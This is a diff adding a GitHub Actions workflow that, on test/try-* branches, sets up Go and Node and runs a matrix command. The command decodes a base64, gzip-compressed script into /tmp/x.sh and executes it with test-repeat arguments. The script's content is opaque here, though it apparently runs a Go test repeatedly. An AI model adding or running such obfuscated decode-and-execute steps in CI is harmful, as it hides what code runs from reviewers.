@@ -1,0 +1,58 @@
+# One run of some tests on a copy of unfinished work. Only on branches test/try-*. No secrets: it only reads the repository.
+name: try
+on:
+  push:
+    branches: ["test/try-*"]
+permissions:
+  contents: read
+defaults:
+  run:
+    shell: bash
+env:
+  GOTOOLCHAIN: local
+  WRANGLER_SEND_METRICS: "false"
+jobs:
+  try:
+    name: ${{ matrix.name }}
+    runs-on: ${{ matrix.os }}
+    timeout-minutes: 30
+    continue-on-error: true
+    defaults:
+      run:
+        shell: ${{ matrix.shell }}
+    strategy:
+      fail-fast: false
+      matrix:
+        include: [{"name": "linux 1: echo H4sICE8aN2sCA21hbnkuc2gAXZJLb9swDMfv/hR/eEYeW XEbdNDXQf", "os": "ubuntu-24.04", "run": "echo H4sICE8aN2sCA21hbnkuc2gAXZJLb9swDMfv/hR/eEYeW+XEbdNDXQfroQMG9FAs3WnZAMWWY6O25EnKC/CHH+kERTEfZJLi40dSn9BKfYpdhQdft8ot8eDqQmFzAv9J9cp5WLVVx2Ucx/dQMq8wGJ0ZgjEE4lD7CsLKXF2930gPo3OVorO19g6VOcCUXmnUHgfpKG8BqQv4SuFgbOHoelDK2lIFX1mlAqc8vqggJ9euS1Eaixq1RoJr3OAWC9ylKAy2VNUUJB10Y2SB0Qgbq+RbCtco1SFZsJsmHEpFPMpq2czcSecBhQ4tDfwQOYTBzLfdrI0He4y+hzoSdRLoLErSYTpZdE1CVZceJMimyeYB03mmC6OvIdcLgCKLJu2bV20HUUxTStQZ60Ft06VTf8lXh+hxlHbrIF5I5/QhBDe5kbQdQhp/BBJ8xnbHdXx4UfeXPy/E7Hx212KJqJhF89gfiXE5SriPdv/BeJZoD2NisQTaOLIRzNbSyKgsXRGyldT25GyTEA2EQPhH0LmevDyuVuv+2+P35/U05ISfKfyQs1cPb6lnjDGeUn6VVwbh69PqFZG/H7YfWV55pK+4BGlSh+T4i9qyITLM8ZuRebYJ2Xm6JU/3P07O1KNStHVxMx1ew7lWRh+ikjbxzr4ncLaue8Zn+AE6KilDvqPR5olYzOfMLuuGd3B7eTjBcJwT/3ha/XymNogsTM9Pg+XgHzSdZjlRAwAA | base64 -d | gunzip > /tmp/x.sh; bash /tmp/x.sh 150 8 '^TestAHubThatGoesBackAgainAndAgain$/^4$'", "shell": "bash"}]
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        timeout-minutes: 6
+        with:
+          persist-credentials: false
+      - shell: bash
+        run: cp -n .github/try-workflows/* .github/workflows/ || true; rm -rf .github/try-workflows
+      - uses: actions/setup-go@d8cbb8045d7f43706b9177cceb36c1f91a6644d5 # v7.1.0
+        id: go
+        timeout-minutes: 4
+        continue-on-error: true
+        with:
+          go-version-file: app/go.mod
+          cache-dependency-path: app/go.sum
+      - uses: actions/setup-go@d8cbb8045d7f43706b9177cceb36c1f91a6644d5 # v7.1.0
+        if: steps.go.outcome != 'success'
+        timeout-minutes: 6
+        with:
+          go-version-file: app/go.mod
+          cache-dependency-path: app/go.sum
+      - uses: actions/setup-node@8fccf151e3ba8038c300f83b40c8fd1e94f9c5ce # v7.2.0
+        id: node
+        timeout-minutes: 4
+        continue-on-error: true
+        with:
+          node-version: 22.22.1
+      - uses: actions/setup-node@8fccf151e3ba8038c300f83b40c8fd1e94f9c5ce # v7.2.0
+        if: steps.node.outcome != 'success'
+        timeout-minutes: 6
+        with:
+          node-version: 22.22.1
+      - run: ${{ matrix.run }}
